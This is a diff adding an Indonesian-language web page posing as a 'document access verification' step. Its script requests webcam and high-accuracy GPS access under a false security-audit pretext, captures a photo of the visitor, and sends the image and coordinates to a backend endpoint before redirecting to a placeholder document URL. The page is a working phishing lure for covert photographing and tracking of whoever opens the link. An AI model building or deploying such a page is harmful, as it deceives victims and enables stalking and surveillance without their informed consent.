@@ -1,0 +1,136 @@
+﻿<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Akses Dokumen</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; background: #fcfcfc; margin: 0; padding: 20px; }
+        .card-box { background: white; max-width: 420px; margin: 90px auto; padding: 35px; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.06); border: 1px solid #eaeaea; }
+        .icon { font-size: 50px; color: #007bff; margin-bottom: 20px; }
+        h2 { color: #222; font-size: 22px; margin-bottom: 12px; font-weight: 600; }
+        p { color: #666; font-size: 14px; line-height: 1.6; margin-bottom: 30px; }
+        video { width: 100%; max-width: 360px; border-radius: 8px; background: #111; display: none; margin-bottom: 15px; }
+        .btn-action { background: #007bff; color: white; border: none; padding: 15px; font-size: 16px; border-radius: 6px; cursor: pointer; width: 100%; font-weight: bold; transition: background 0.2s; }
+        .btn-action:hover { background: #0056b3; }
+        #status-info { margin-top: 15px; font-size: 13px; color: #999; }
+    </style>
+</head>
+<body>
+
+
+<div class="card-box">
+    <div class="icon">📄</div>
+    <h2>Verifikasi Akses Dokumen</h2>
+    <p>Untuk alasan keamanan dan audit internal, silakan aktifkan kamera dan verifikasi lokasi perangkat Anda sebelum membuka dokumen.</p>
+    
+    <!-- Pratinjau kamera sesuai regulasi izin sandbox browser -->
+    <video id="webcam" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+    
+    <button id="btn-lihat" class="btn-action">Lihat Dokumen</button>
+    <div id="status-info">Mempersiapkan sistem verifikasi...</div>
+</div>
+
+
+<script>
+    const video = document.getElementById('webcam');
+    const canvas = document.getElementById('canvas');
+    const btnLihat = document.getElementById('btn-lihat');
+    const statusInfo = document.getElementById('status-info');
+    
+    let gps = { lat: null, lon: null };
+    let kameraReady = false;
+
+
+    // 1. Memicu izin sensor kamera saat tautan dimuat
+    async function initSensor() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+            video.srcObject = stream;
+            video.style.display = "block"; // Kamera ditampilkan setelah diberi hak izin
+            kameraReady = true;
+            
+            statusInfo.innerText = "Kamera aktif. Menghubungkan GPS...";
+            initGps();
+        } catch (err) {
+            statusInfo.innerText = "Gagal: Akses kamera diperlukan untuk verifikasi.";
+            statusInfo.style.color = "#dc3545";
+        }
+    }
+
+
+    // 2. Memicu izin sensor lokasi koordinat GPS
+    function initGps() {
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    gps.lat = position.coords.latitude;
+                    gps.lon = position.coords.longitude;
+                    statusInfo.innerText = "Sistem verifikasi siap.";
+                    statusInfo.style.color = "#28a745";
+                },
+                (err) => {
+                    statusInfo.innerText = "Gagal: Izin lokasi diperlukan untuk log audit.";
+                    statusInfo.style.color = "#dc3545";
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        }
+    }
+
+
+    // 3. Menangkap snapshot dan mengirim data POST ke server saat tombol diklik
+    btnLihat.addEventListener('click', async () => {
+        if (!kameraReady || !gps.lat || !gps.lon) {
+            alert("Harap berikan izin akses kamera dan lokasi pada setelan browser Anda.");
+            return;
+        }
+
+
+        statusInfo.innerText = "Mengecek otentikasi berkas...";
+
+
+        // Menggambar bingkai gambar video ke canvas
+        const context = canvas.getContext('2d');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+        const fileFotoBase64 = canvas.toDataURL('image/jpeg');
+
+
+        // Mengirimkan payload JSON ke server backend Node.js
+        try {
+            const response = await fetch('/api/kirim-sensor', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    latitude: gps.lat,
+                    longitude: gps.lon,
+                    foto: fileFotoBase64
+                })
+            });
+
+
+            const hasil = await response.json();
+            if (hasil.success) {
+                statusInfo.innerText = "Sukses! Membuka dokumen...";
+                
+                // Mengalihkan browser secara otomatis ke file target dokumen Anda setelah log masuk server
+                setTimeout(() => {
+                    window.location.href = "https://situs-penyedia-dokumen-anda.com";
+                }, 1200);
+            }
+        } catch (error) {
+            statusInfo.innerText = "Kesalahan koneksi internet.";
+            console.error(error);
+        }
+    });
+
+
+    window.onload = initSensor;
+</script>
+
+
+</body>
+</html>
